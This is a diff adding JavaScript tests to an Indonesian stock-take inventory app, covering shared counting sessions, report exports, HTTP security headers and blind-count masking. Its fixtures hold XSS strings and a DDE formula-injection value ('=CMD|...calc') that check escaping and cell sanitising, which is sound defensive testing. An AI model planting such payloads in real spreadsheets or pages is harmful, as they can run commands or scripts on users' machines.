+    // 4. Solo STO Flow -> Ledger Projection + Duplicate Tag Validation + Finalize -> _Ringkasan_STO & _Hasil_STO + exportPdf/Excel
+    vm.runInContext(`
+      appState.sessionId = 'SOLO-E2E-1';
+      appState.sessionDocConfig = { tolerancePercent: 2, blindCount: false, requireTag: true, cutOffAt: '2026-12-09T12:00:00Z', periodId: 'PRD-E2E' };
+      const proj = applyLedgerProjectionToStoRows(appState.currentAccount ? ${JSON.stringify([
+        { 'Material Code': 'MAT-01', 'Material Name': 'Baut <script>x</script> M8', 'Batch': 'B1', 'Lokasi': 'RAK-1', 'Stok Inventory': 10, 'Unit': 'Pcs' },
+        { 'Material Code': 'MAT-02', 'Material Name': 'Mur M8', 'Batch': 'B2', 'Lokasi': 'RAK-2', 'Stok Inventory': 20, 'Unit': 'Pcs' }
+      ])} : [], []);
+    `, devAdmin.ctx);
+    const liveMutRes = await devAdmin.ctx.callApi('listMutations', { sheetName: 'Gudang_E2E', activeOnly: true });
+    devAdmin.ctx.__liveMuts = liveMutRes.mutations;
+    vm.runInContext(`
+      const mBase = [
+        { 'Material Code': 'MAT-01', 'Material Name': 'Baut <script>x</script> M8', 'Batch': 'B1', 'Lokasi': 'RAK-1', 'Stok Inventory': 10, 'Unit': 'Pcs' },
+        { 'Material Code': 'MAT-02', 'Material Name': 'Mur M8', 'Batch': 'B2', 'Lokasi': 'RAK-2', 'Stok Inventory': 20, 'Unit': 'Pcs' }
+      ];
+      appState.rows = applyLedgerProjectionToStoRows(mBase, __liveMuts, { sheetName: 'Gudang_E2E', periodId: liveMutResPeriod = '${liveMutRes.activePeriod.periodId}' }).rows;
+      // MAT-01@RAK-1 projected=12, MAT-01@RAK-9 projected=4, MAT-02@RAK-2=20
+      appState.rows.forEach((r, idx) => {
+        if (r['Material Code'] === 'MAT-01' && r['Lokasi'] === 'RAK-1') { r.stokFisik = 12; r.tagNo = 'T-001'; }
+        else if (r['Material Code'] === 'MAT-01' && r['Lokasi'] === 'RAK-9') { r.stokFisik = 4; r.tagNo = 'T-002'; }
+        else { r.stokFisik = 18; r.tagNo = 'T-003'; r.reasonCode = 'Selisih qty'; r.recounted = true; }
+      });
+      invalidateTagIndex();
+    `, devAdmin.ctx);
+
+    const saveSoloRes = await devAdmin.ctx.saveSamplingSession('final', true);
+    assert.strictEqual(saveSoloRes.ok, true);
+    assert.ok(ss.getSheetByName('_Ringkasan_STO').getLastRow() >= 2);
+    assert.ok(ss.getSheetByName('_Hasil_STO').getLastRow() >= 4);
+
+    // Verify restored exportPdf(), Blind Count PDF masking, buildStoAuditData iraMaster, exportExcel(), and exportErpReconciliationExcel()
+    const soloAudit = vm.runInContext(`buildStoAuditData(appState.rows, { tolerancePercent: 2, warehouseName: 'Gudang E2E', sheetName: 'Gudang_E2E', status: 'final' })`, devAdmin.ctx);
+    assert.strictEqual(soloAudit.hasLedgerProjection, true);
+    assert.strictEqual(typeof soloAudit.iraMaster, 'number');
+    assert.strictEqual(soloAudit.iraMaster, 0);
+
+    await devAdmin.ctx.exportPdf();
+    assert.strictEqual(adminExports.pdfSaves.length, 1);
+    const soloPdfText = adminExports.pdfSaves[0].pages[0].map(p => p.txt).join(' | ');
+    assert.ok(soloPdfText.includes('Laporan Stock Take Opname (STO)'));
+    assert.ok(soloPdfText.includes('MAT-01'));
+    assert.ok(soloPdfText.includes('IRA: 66.7%'));
+
+    await devAdmin.ctx.exportPdf(vm.runInContext('appState.rows', devAdmin.ctx), { sheetName: 'Gudang_E2E', status: 'draft', blindCount: true });
+    assert.strictEqual(adminExports.pdfSaves.length, 2);
+    const blindPdfText = adminExports.pdfSaves[1].pages[0].map(p => p.txt).join(' | ');
+    assert.ok(blindPdfText.includes('Mode Blind Count aktif'));
+    assert.ok(!blindPdfText.includes('IRA: 66.7%'));
+
+    await devAdmin.ctx.exportExcel();
+    await devAdmin.ctx.exportErpReconciliationExcel();
+    assert.strictEqual(adminExports.xlsxSaves.length, 2);
+    assert.deepStrictEqual(adminExports.xlsxSaves[1].wb.SheetNames, ['Rekonsiliasi Lengkap', 'Usulan Adjustment ERP']);
+
+    // 5. Multi-Device Sesi Bersama (Admin Starts -> OpB Joins -> Duplicate Tag Reject -> STALE Guard -> Shared Finish -> History & Dashboard)
+    const shStart = await devAdmin.ctx.callApi('sharedStart', { sheetName: 'Gudang_E2E', requireTag: true });
+    assert.strictEqual(shStart.ok, true);
+
+    const shJoinOpB = await devOpB.ctx.callApi('sharedPull', { sessionId: shStart.sessionId, since: 0 });
+    assert.strictEqual(shJoinOpB.ok, true);
+    assert.strictEqual(shJoinOpB.docConfig.hasBaseline, true);
+
+    // Operator B pushes count for MAT-01@RAK-1 with TAG-100
+    const pushOpB1 = await devOpB.ctx.callApi('sharedPush', {
+      sessionId: shStart.sessionId,
+      entries: [{ eid: 'opb_entry_0001', code: 'MAT-01', name: 'Baut', batch: 'B1', lokasi: 'RAK-1', qty: 12, tagNo: 'TAG-100' }]
+    });
+    assert.strictEqual(pushOpB1.ok, true);
+    assert.deepStrictEqual(pushOpB1.accepted, ['opb_entry_0001']);
+
+    // Operator B tries duplicate TAG-100 on MAT-02 -> server rejects!
+    const pushOpB2 = await devOpB.ctx.callApi('sharedPush', {
+      sessionId: shStart.sessionId,
+      entries: [{ eid: 'opb_entry_0002', code: 'MAT-02', name: 'Mur', batch: 'B2', lokasi: 'RAK-2', qty: 20, tagNo: 'tag-100' }]
+    });
+    assert.strictEqual(pushOpB2.ok, true);
+    assert.deepStrictEqual(pushOpB2.rejected, ['opb_entry_0002']);
+
+    // Admin tries sharedFinish with stale seq=0 -> server returns STALE!
+    const finStale = await devAdmin.ctx.callApi('sharedFinish', { sessionId: shStart.sessionId, seq: 0 });
+    assert.strictEqual(finStale.ok, false);
+    assert.strictEqual(finStale.code, 'STALE');
+
+    // Admin pulls latest seq then finishes cleanly
+    const adminPull = await devAdmin.ctx.callApi('sharedPull', { sessionId: shStart.sessionId, since: 0 });
+    const finOk = await devAdmin.ctx.callApi('sharedFinish', { sessionId: shStart.sessionId, seq: adminPull.seq });
+    assert.strictEqual(finOk.ok, true);
+    assert.ok(finOk.rows.find(r => r['Material Code'] === 'MAT-01' && r['Lokasi'] === 'RAK-1').stokFisik === 12);
+
+    // listGroupSessions & getTrend return the finished sessions (testing Code.gs fixed 5th docCfg arg & reserved guard)
+    const grpList = await devAdmin.ctx.callApi('listGroupSessions', { groupId: 'Gudang_E2E' });
+    assert.strictEqual(grpList.ok, true);
+    assert.strictEqual(grpList.sessions.length, 2);
+    assert.strictEqual((await devAdmin.ctx.callApi('listGroupSessions', { groupId: '_Users' })).code, 'FORBIDDEN');
+    assert.strictEqual((await devAdmin.ctx.callApi('getTrend', { groupId: '[Users' })).code, 'FORBIDDEN');
+
+    // Dashboard loads sessions + mutations -> renders UI -> exports Dashboard PDF & Excel
+    vm.runInContext(`appState.currentAccount = { id: 'e2e1', name: 'Gudang E2E', sheetName: 'Gudang_E2E' };`, devAdmin.ctx);
+    await devAdmin.ctx.enterDashboardPage(true);
+    assert.ok(devAdmin.ensureEl('dashboard-root').innerHTML.includes('Gudang E2E'));
+    await devAdmin.ctx.dashExportPdf();
+    await devAdmin.ctx.dashExportExcel();
+    assert.strictEqual(adminExports.pdfSaves.length, 3);
+    assert.strictEqual(adminExports.xlsxSaves.length, 3);
+
+    // Admin closes period -> moves active mutations to _Mutasi_Arsip and opens a new OPEN period
+    const closePer = await devAdmin.ctx.callApi('closePeriod', { sheetName: 'Gudang_E2E', reason: 'E2E_CLOSE' });
+    assert.strictEqual(closePer.ok, true);
+    assert.strictEqual(closePer.archivedCount, 3);
+    assert.ok(ss.getSheetByName('_Mutasi_Arsip').getLastRow() >= 4);
+    assert.strictEqual(ss.getSheetByName('_Mutasi').getLastRow(), 1); // header only after archive
+
+    [devAdmin, devOpB].forEach(d => {
+      if (typeof d.ctx.stopSamplingVisibilityRefresh === 'function') d.ctx.stopSamplingVisibilityRefresh();
+      if (typeof d.ctx.stopHomeLivePoll === 'function') d.ctx.stopHomeLivePoll();
+    });
+  });
+
+  // ====== TEST 20: LIVE EXPRESS HTTP SERVER E2E ROUTES & SECURITY HEADERS ======
+  await test('Express server serves static/PWA routes & /app-config.json with security headers and blocks internal files with 404', async () => {
+    const testPort = await new Promise((resolve, reject) => {
+      const srv = net.createServer();
+      srv.listen(0, '127.0.0.1', () => {
+        const port = srv.address().port;
+        srv.close(() => resolve(port));
+      });
+      srv.on('error', reject);
+    });
+    const testCloudUrl = 'https://script.google.com/macros/s/runtime-test/exec';
+    const child = spawn(process.execPath, [path.join(ROOT, 'server.js')], {
+      env: { ...process.env, PORT: String(testPort), STO_CLOUD_URL: testCloudUrl },
+      stdio: ['ignore', 'pipe', 'pipe']
+    });
+
+    const waitReady = () => new Promise((resolve, reject) => {
+      let out = '';
+      const timer = setTimeout(() => reject(new Error('Server start timeout: ' + out)), 5000);
+      child.stdout.on('data', chunk => {
+        out += chunk.toString();
+        if (out.includes(`:${testPort}`)) { clearTimeout(timer); resolve(); }
+      });
+      child.stderr.on('data', chunk => { out += chunk.toString(); });
+      child.on('exit', (code) => { clearTimeout(timer); reject(new Error('Server exited early: ' + code + ' ' + out)); });
+    });
+
+    const httpGet = (reqPath, headers = {}) => new Promise((resolve, reject) => {
+      const req = http.get({ host: '127.0.0.1', port: testPort, path: reqPath, headers }, res => {
+        const chunks = [];
+        res.on('data', c => chunks.push(c));
+        res.on('end', () => resolve({ status: res.statusCode, headers: res.headers, body: Buffer.concat(chunks).toString('utf8') }));
+      });
+      req.on('error', reject);
+    });
+
+    try {
+      await waitReady();
+      const publicPaths = [
+        '/', '/index.html', '/offline.html', '/manifest.json', '/sw.js', '/styles/app.css',
+        '/xlsx.min.js', '/xlsx-worker.js', '/jspdf.min.js', '/icon.svg',
+        '/pwa-192x192.png', '/pwa-512x512.png', '/pwa-maskable-512x512.png', '/apple-touch-icon.png',
+        '/js/core/config.js', '/js/core/storage.js', '/js/core/api.js', '/js/core/projection.js', '/js/core/events.js',
+        '/js/features/sampling.js', '/js/features/mutations.js', '/js/features/reports-upload.js', '/js/features/dashboard.js', '/js/features/app.js'
+      ];
+      for (const p of publicPaths) {
+        const r = await httpGet(p);
+        assert.strictEqual(r.status, 200, `Expected HTTP 200 for ${p}, got ${r.status}`);
+        assert.strictEqual(r.headers['x-content-type-options'], 'nosniff');
+        assert.strictEqual(r.headers['referrer-policy'], 'strict-origin-when-cross-origin');
+      }
+      const swRes = await httpGet('/sw.js');
+      assert.ok(String(swRes.headers['cache-control'] || '').includes('no-store'));
+
+      const cfgRes = await httpGet('/app-config.json');
+      assert.strictEqual(cfgRes.status, 200);
+      assert.ok(String(cfgRes.headers['cache-control'] || '').includes('no-store'));
+      assert.strictEqual(JSON.parse(cfgRes.body).cloudSyncUrl, testCloudUrl);
+
+      const blockedPaths = ['/Code.gs', '/server.js', '/AGENT.md', '/package.json', '/tests/run.js'];
+      for (const bp of blockedPaths) {
+        const r = await httpGet(bp);
+        assert.strictEqual(r.status, 404, `Expected HTTP 404 for internal file ${bp}, got ${r.status}`);
+      }
+    } finally {
+      child.kill('SIGTERM');
+    }
+  });
+
+  // ====== TEST 21: SOUND PREF, EXCEL SANITIZATION, ZONE PROGRESS & TAG SPOTLIGHT ======
+  await test('Sound preferences, sanitizeExcelCell, computeRakProgress & Tag Lookup/Spotlight work cleanly', () => {
+    const { ctx } = createAppSandbox();
+
+    // 1. Sound preferences
+    assert.strictEqual(ctx.isSoundEnabled(), true);
+    ctx.setSoundEnabled(false, true);
+    assert.strictEqual(ctx.isSoundEnabled(), false);
+    assert.strictEqual(ctx.playTxSound('count', 't1'), false);
+    ctx.setSoundEnabled(true, true);
+    assert.strictEqual(ctx.isSoundEnabled(), true);
+
+    // 2. Excel formula injection neutralization
+    assert.strictEqual(ctx.sanitizeExcelCell('=CMD|"/C calc"!A0'), "'=CMD|\"/C calc\"!A0");
+    assert.strictEqual(ctx.sanitizeExcelCell('+1+1'), "'+1+1");
+    assert.strictEqual(ctx.sanitizeExcelCell('-2+3'), "'-2+3");
+    assert.strictEqual(ctx.sanitizeExcelCell('@SUM(A1:A2)'), "'@SUM(A1:A2)");
+    assert.strictEqual(ctx.sanitizeExcelCell('\t=1'), "'\t=1");
+    assert.strictEqual(ctx.sanitizeExcelCell('Normal Material 123'), 'Normal Material 123');
+    assert.strictEqual(ctx.sanitizeExcelCell(42), 42);
+
+    // 3. Zone progress + Tag Lookup + buildTagSpotlightHtml (CSP safe & XSS escaped)
+    const tagTest = vm.runInContext(`
+      (() => {
+        const rows = [
+          { 'Material Code': 'SKU-1', 'Material Name': 'Baut <img src=x onerror=alert(1)>', Batch: 'B1', Lokasi: 'RAK-A', stokSistem: 10, stokFisik: 10, tagNo: 'TAG-001, TAG-002' },
+          { 'Material Code': 'SKU-2', 'Material Name': 'Mur M10', Batch: 'B2', Lokasi: 'RAK-A', stokSistem: 5, stokFisik: 5, tagNo: 'TAG-010' },
+          { 'Material Code': 'SKU-3', 'Material Name': 'Ring', Batch: '', Lokasi: 'RAK-B', stokSistem: 8, stokFisik: '', tagNo: '' }
+        ];
+        const prog = computeRakProgress(rows);
+        const tagHits = findRowsByTagQuery(rows, 'TAG-001');
+        const allTagged = findRowsByTagQuery(rows, '', true);
+        const audit = buildStoAuditData(rows, { status: 'final', blindCount: false });
+        const spotlight = buildTagSpotlightHtml(audit.items, 'TAG-001', { showSessionBtn: true });
+        return { prog, tagHitsCount: tagHits.length, firstHitCode: tagHits[0] && tagHits[0].r['Material Code'], allTaggedCount: allTagged.length, spotlight };
+      })()
+    `, ctx);
+
+    assert.strictEqual(tagTest.prog.totalRacks, 2);
+    assert.strictEqual(tagTest.prog.doneRacks, 1);
+    assert.strictEqual(tagTest.prog.racks[0].done, true);
+    assert.strictEqual(tagTest.prog.racks[1].done, false);
+    assert.strictEqual(tagTest.tagHitsCount, 1);
+    assert.strictEqual(tagTest.firstHitCode, 'SKU-1');
+    assert.strictEqual(tagTest.allTaggedCount, 2);
+    assert.ok(tagTest.spotlight.includes('TAG-001'));
+    assert.ok(!tagTest.spotlight.includes('<img src=x'), 'Unescaped HTML tag in spotlight');
+    assert.ok(!/\son[a-z]+\s*=/i.test(tagTest.spotlight.replace(/&lt;[^&]+&gt;/g, '')), 'Unexpected inline event handler in spotlight');
+  });
+
+  // ====== TEST 22: BLIND COUNT MASKING (FRONTEND + BACKEND) & DRAFT OWNERSHIP ======
+  await test('Blind Count live masking & Code.gs draft ownership enforcement protect blind & private sessions', () => {
+    const { ctx } = createAppSandbox();
+
+    // Frontend blind masking: operator viewing draft/shared session with blindCount:true sees masked audit
+    const feMask = vm.runInContext(`
+      (() => {
+        appState.auth = { token: 't', username: 'budi', role: 'operator' };
+        const opLive = isBlindLiveSession('shared', { blindCount: true });
+        const opFinal = isBlindLiveSession('final', { blindCount: true });
+        const rows = [{ 'Material Code': 'M1', 'Material Name': 'Item 1', Lokasi: 'R1', stokSistem: 50, stokFisik: 45 }];
+        const maskedAudit = buildStoAuditData(rows, { status: 'shared', blindMask: opLive });
+        appState.auth.role = 'admin';
+        const adminLive = isBlindLiveSession('shared', { blindCount: true });
+        return { opLive, opFinal, adminLive, maskedIra: maskedAudit.summary.ira, maskedSis: maskedAudit.totalSistem, maskedNet: maskedAudit.netSelisih, firstMasked: maskedAudit.items[0].blindMasked, firstStatus: maskedAudit.items[0].statusLabel };
+      })()
+    `, ctx);
+    assert.strictEqual(feMask.opLive, true);
+    assert.strictEqual(feMask.opFinal, false);
+    assert.strictEqual(feMask.adminLive, false);
+    assert.strictEqual(feMask.maskedIra, null);
+    assert.strictEqual(feMask.maskedSis, null);
+    assert.strictEqual(feMask.maskedNet, null);
+    assert.strictEqual(feMask.firstMasked, true);
+    assert.ok(feMask.firstStatus.includes('Blind'));
+
+    // Backend Code.gs: maskBlindStats, handleLoadSession, handleListGroupSessions, handleListActiveSessions & draft ownership
+    function makeMockSs(initial) {
+      const sheets = new Map();
+      function mk(name, rows) {
+        const data = rows.map(r => r.slice());
+        return {
+          getName: () => name,
+          getLastRow: () => data.length,
+          getLastColumn: () => data.reduce((m, r) => Math.max(m, r.length), 0),
+          getMaxRows: () => Math.max(50, data.length),
+          getMaxColumns: () => Math.max(20, data.reduce((m, r) => Math.max(m, r.length), 0)),
+          appendRow: (row) => data.push(row.slice()),
+          getDataRange: () => ({ getValues: () => data.map(r => r.slice()) }),
+          getRange: (r1, c1, nr = 1, nc = 1) => ({
+            getValues: () => {
+              const out = [];
+              for (let r = 0; r < nr; r++) {
+                const row = data[r1 - 1 + r] || [];
+                const sl = [];
+                for (let c = 0; c < nc; c++) sl.push(row[c1 - 1 + c] !== undefined ? row[c1 - 1 + c] : '');
+                out.push(sl);
+              }
+              return out;
+            }
+          })
+        };
+      }
+      Object.entries(initial).forEach(([k, v]) => sheets.set(k, mk(k, v)));
+      return {
+        getSpreadsheetTimeZone: () => 'Asia/Jakarta',
+        getSheets: () => [...sheets.values()],
+        getSheetByName: (n) => sheets.get(n) || null,
+        insertSheet: (n) => { const s = mk(n, []); sheets.set(n, s); return s; }
+      };
+    }
+
+    const blindRows = JSON.stringify([
+      { 'Material Code': 'K1', 'Material Name': 'Kabel', Lokasi: 'R1', stokSistem: 20, stokFisik: 15, countedBy: 'andi' },
+      { 'Material Code': 'K2', 'Material Name': 'Pipa', Lokasi: 'R2', stokSistem: 10, stokFisik: '' }
+    ]);
+    const ssBlind = makeMockSs({
+      _Config: [['key', 'value'], ['blindCount', 'true'], ['tolerancePercent', '2']],
+      _Sessions: [
+        ['sessionId', 'sheetName', 'status', 'docConfig', 'dataJson', 'operator', 'groupId', 'area', 'samplingType', 'cloudSynced', 'updatedAt'],
+        ['DR-ANDI', 'Gudang_B', 'draft', JSON.stringify({ blindCount: true }), blindRows, 'andi', 'Gudang_B', '', 'full', 'yes', '2026-12-05T10:00:00Z'],
+        ['FIN-ANDI', 'Gudang_B', 'final', JSON.stringify({ blindCount: true }), blindRows, 'andi', 'Gudang_B', '', 'full', 'yes', '2026-12-04T10:00:00Z']
+      ]
+    });
+    const gasCtx = vm.createContext({
+      console, Date, Math, Number, String, Boolean, Array, Object, JSON, RegExp, Error, isFinite, isNaN,
+      Utilities: { getUuid: () => 'u1', formatDate: (d) => new Date(d).toISOString().slice(0, 10) },
+      SpreadsheetApp: { getActiveSpreadsheet: () => ssBlind, WrapStrategy: { CLIP: 'CLIP' }, BorderStyle: { SOLID: 'SOLID' } },
+      CacheService: { getScriptCache: () => ({ get: () => null, put: () => {}, remove: () => {} }) },
+      PropertiesService: { getScriptProperties: () => ({ getProperty: () => null, setProperty: () => {} }) }
+    });
+    vm.runInContext(readRel('Code.gs'), gasCtx, { filename: 'Code.gs' });
+
+    // Other operator cannot load Andi's private draft
+    const denyDraft = gasCtx.handleLoadSession({ sessionId: 'DR-ANDI' }, { username: 'budi', role: 'operator' });
+    assert.strictEqual(denyDraft.ok, false);
+    assert.strictEqual(denyDraft.code, 'FORBIDDEN');
+
+    // Owner (andi) loading blind live draft receives masked stats (counted=1, pending=1, ira=null, blindMasked=true)
+    const ownerDraft = gasCtx.handleLoadSession({ sessionId: 'DR-ANDI' }, { username: 'andi', role: 'operator' });
+    assert.strictEqual(ownerDraft.ok, true);
+    assert.strictEqual(ownerDraft.stats.blindMasked, true);
+    assert.strictEqual(ownerDraft.stats.ira, null);
+    assert.strictEqual(ownerDraft.stats.counted, 1);
+    assert.strictEqual(ownerDraft.stats.pending, 1);
+
+    // Admin sees unmasked stats even on draft, and final session is unmasked for operators too
+    const adminDraft = gasCtx.handleLoadSession({ sessionId: 'DR-ANDI' }, { username: 'admin', role: 'admin' });
+    assert.strictEqual(adminDraft.stats.blindMasked, undefined);
+    assert.strictEqual(adminDraft.stats.ira, 0);
+
+    const opFinal = gasCtx.handleLoadSession({ sessionId: 'FIN-ANDI' }, { username: 'budi', role: 'operator' });
+    assert.strictEqual(opFinal.ok, true);
+    assert.strictEqual(opFinal.stats.blindMasked, undefined);
+
+    // List endpoints filter out private drafts of other operators & mask blind drafts
+    const activeForBudi = gasCtx.handleListActiveSessions({ sheetName: 'Gudang_B' }, { username: 'budi', role: 'operator' });
+    assert.strictEqual(activeForBudi.sessions.some(s => s.sessionId === 'DR-ANDI'), false);
+    const activeForAndi = gasCtx.handleListActiveSessions({ sheetName: 'Gudang_B' }, { username: 'andi', role: 'operator' });
+    assert.strictEqual(activeForAndi.sessions[0].stats.blindMasked, true);
+    const trendForAndi = gasCtx.handleGetTrend({ groupId: 'Gudang_B' }, { username: 'andi', role: 'operator' });
+    assert.strictEqual(trendForAndi.trend.length, 1);
+    assert.strictEqual(trendForAndi.trend[0].date, '2026-12-04');
+    assert.strictEqual(trendForAndi.trend[0].short, 1);
+  });
+
+  console.log(`\nSummary: ${passed} passed, ${failed} failed`);
+  if (failed > 0) process.exitCode = 1;
+}
+
+main().catch((err) => {
+  console.error(err);
+  process.exitCode = 1;
+});
